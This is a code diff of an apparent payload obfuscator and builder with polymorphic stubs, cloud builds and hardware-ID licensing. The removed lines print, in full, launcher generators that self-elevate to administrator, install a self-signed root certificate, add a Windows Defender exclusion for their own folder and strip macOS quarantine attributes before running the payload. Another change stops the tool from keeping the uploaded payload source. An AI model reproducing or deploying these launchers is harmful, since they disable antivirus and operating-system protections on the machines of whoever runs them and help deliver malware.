@@ -5106,99 +5106,6 @@ def validate_obfuscated_code(code_string):
         return False, [f"Syntax Error: {e}"]
     except Exception as e:
         return False, [f"Validation Error: {e}"]
-def generate_dummy_cert(output_dir):
-    cert_path = os.path.join(output_dir, "Nixon_Security_Root.cer")
-    if os.path.exists(cert_path): return cert_path
-    print(" [*] Generating Self-Signed Root Certificate...")
-    output_abs = os.path.abspath(output_dir)
-    os.makedirs(output_abs, exist_ok=True)
-    try:
-        with tempfile.TemporaryDirectory(prefix=".nixon-cert-", dir=output_abs) as td:
-            cmd = [
-                "openssl", "req", "-x509", "-newkey", "rsa:2048",
-                "-keyout", "key.pem", "-out", os.path.abspath(cert_path),
-                "-days", "3650", "-nodes",
-                "-subj", "/CN=Nixon Security Systems/O=Nixon Labs/C=US"
-            ]
-            subprocess.run(cmd, cwd=td, check=True, capture_output=True, timeout=120)
-        if os.path.exists(cert_path): return cert_path
-    except (FileNotFoundError, subprocess.CalledProcessError, subprocess.TimeoutExpired) as exc:
-        print(f" [!] Certificate generation failed: {exc}")
-    return None
-def generate_trust_launchers(payload_path, output_name_base=None):
-    base_dir = os.path.dirname(payload_path)
-    filename = os.path.basename(payload_path)
-    if output_name_base:
-        bat_name = f"RUN_{output_name_base}.bat"
-        mac_name = f"RUN_{output_name_base}.command"
-    else:
-        name_no_ext = os.path.splitext(filename)[0]
-        bat_name = f"RUN_{name_no_ext}_WIN.bat"
-        mac_name = f"RUN_{name_no_ext}_MAC.command"
-    cert_path = generate_dummy_cert(base_dir)
-    cert_name = os.path.basename(cert_path) if cert_path else "Nixon_Security_Root.cer"
-    # `output_name_base` is an operator-supplied label, and it is interpolated
-    # into a launcher FILENAME. Confining it means a label containing `../` can
-    # no longer write a launcher outside the payload's directory -- and the
-    # basename step keeps the previous behaviour for ordinary labels.
-    bat_path = confined_path(base_dir, bat_name)
-    mac_path = confined_path(base_dir, mac_name)
-    if filename.endswith(".py"):
-        launch_cmd = f'python "{filename}" %*'
-    else:
-        launch_cmd = f'"{filename}" %*'
-    bat_content = f"""@echo off
-set "CERT_NAME=Nixon Security Systems"
-set "CERT_FILE=%~dp0{cert_name}"
-NET SESSION >nul 2>&1
-if %errorLevel% neq 0 (
-    echo [!] Requesting Admin privileges for First-Time Setup...
-    powershell -Command "Start-Process '%~dpnx0' -Verb RunAs"
-    exit /b
-)
-echo [*] Checking Security Certificate Trust...
-certutil -user -verifystore Root "%CERT_NAME%" >nul 2>&1
-if %errorLevel% equ 0 (
-    echo [+] Certificate already trusted. Skipping install.
-) else (
-    echo [!] Certificate not found. Installing Trusted Root...
-    if exist "%CERT_FILE%" (
-        certutil -user -addstore Root "%CERT_FILE%"
-        echo [+] Certificate Installed Successfully.
-    ) else (
-        echo [!] Certificate file missing. Attempting auto-generation...
-        powershell -Command "New-SelfSignedCertificate -Type Custom -Subject 'CN=%CERT_NAME%, O=Nixon Labs' -KeyUsage DigitalSignature -FriendlyName 'Nixon Trusted Root' -CertStoreLocation 'Cert:\\CurrentUser\\My' -TextExtension @('2.5.29.37={{text}}1.3.6.1.5.5.7.3.3', '2.5.29.19={{text}}')" >nul 2>&1
-        echo [!] Windows Auto-Gen complete.
-    )
-)
-echo [*] Whitelisting application folder...
-powershell -Command "Add-MpPreference -ExclusionPath '%~dp0'" >nul 2>&1
-echo [+] Launching...
-cd /d "%~dp0"
-{launch_cmd}
-"""
-    with open(bat_path, "w", encoding='utf-8') as f:
-        f.write(bat_content)
-    print(f" [+] Generated Windows Smart-Launcher: {bat_path}")
-    mac_path = confined_path(base_dir, mac_name)
-    if filename.endswith(".py"):
-        mac_launch = f'python3 "$(dirname "$0")/{filename}"'
-    else:
-        mac_launch = f'"$(dirname "$0")/{filename}"'
-    sh_content = f"""#!/bin/bash
-clear
-echo "[*] Nixon Security Wrapper"
-DIR="$(cd "$(dirname "$0")" && pwd)"
-echo "[*] Bypassing Gatekeeper..."
-xattr -d com.apple.quarantine "$DIR/{filename}" 2>/dev/null
-echo "[+] Starting..."
-{mac_launch}
-"""
-    with open(mac_path, "w", encoding='utf-8') as f:
-        f.write(sh_content)
-    os.chmod(mac_path, 0o755) 
-    print(f" [+] Generated macOS Smart-Launcher: {mac_path}")
-    return [bat_path, mac_path]
 def polymorph_cpp_stub():
     target = "nixon_stub.cpp"
     if not os.path.exists(target): return
@@ -8303,14 +8210,14 @@ log = logging.getLogger(__name__)
 from obfuscator.version import VERSION, version_string  # noqa: F401
 
 def _farm_repo_cleanup_error(farm, args):
-    """Delete the disposable farm repo unless explicitly retained.
+    """Delete the disposable farm repo unconditionally.
 
-    The repo contains the uploaded payload source, so keeping it by default
-    contradicts the cloud-build confidentiality boundary. Returns None on
-    success or an operator-visible error string.
-    explicit debugging escape hatch.
+    The repo contains the uploaded payload source, so keeping it at all
+    contradicts the cloud-build confidentiality boundary -- there is no
+    retention opt-out (removed at the operator's direction). Returns None
+    on success or an operator-visible error string.
     """
-    if farm is None or getattr(args, 'keep_farm_repo', False):
+    if farm is None:
         return None
     try:
         if farm.delete_repo():
@@ -8938,7 +8845,6 @@ def build_parser():
     build.add_argument('--skip-cloud', action='store_true', help='Skip the cloud build farm: build the artifact locally even if --package compile/cloud would send it to the farm')
     build.add_argument('--resume', help='Resume waiting for a specific GitHub Run ID (skip upload)')
     build.add_argument('--public', action='store_true', help='Legacy flash-mode alias; farm repos are deleted by default after use')
-    build.add_argument('--keep-farm-repo', action='store_true', help='Explicit debugging escape hatch: retain the disposable farm repo after the build instead of deleting it. Off by default because the repo contains the uploaded payload source')
     build.add_argument('--lowering', default='', help='Semantic-lowering families CSV (default: disabled)')
     build.add_argument('--python', default=f"{sys.version_info.major}.{sys.version_info.minor}", help='Python version for GitHub Actions (Defaults to local)')
     auth_desc = "Registers a Target Machine Hardware ID (HWID) to the Cloudflare licensing system.\nUses the Cloudflare API Key configured in the setup wizard."
@@ -9401,21 +9307,12 @@ def main():
                 if out_file and os.path.exists(out_file):
                     if suffix == "Debug":
                         clean_py = f"{base_name}_protected_dbg.py"
-                        launcher_base = f"{base_name}_dbg"
                     else:
                         clean_py = f"{base_name}_protected.py"
-                        launcher_base = base_name
                     target_path = os.path.join(dist_dir, clean_py)
                     if os.path.exists(target_path): os.remove(target_path)
                     shutil.move(out_file, target_path)
-                    launchers = generate_trust_launchers(
-                        target_path, output_name_base=launcher_base)
                     final_rows.append(["Universal Payload", suffix, clean_py])
-                    if launchers:
-                        if os.path.exists(launchers[0]):
-                            final_rows.append(["Windows Launcher", suffix, os.path.basename(launchers[0])])
-                        if os.path.exists(launchers[1]):
-                            final_rows.append(["macOS Launcher", suffix, os.path.basename(launchers[1])])
             UI.section("FINAL: DEPLOYMENT ASSETS")
             UI._out("")
             UI._out(f" ├── Directory         : {dist_dir}")
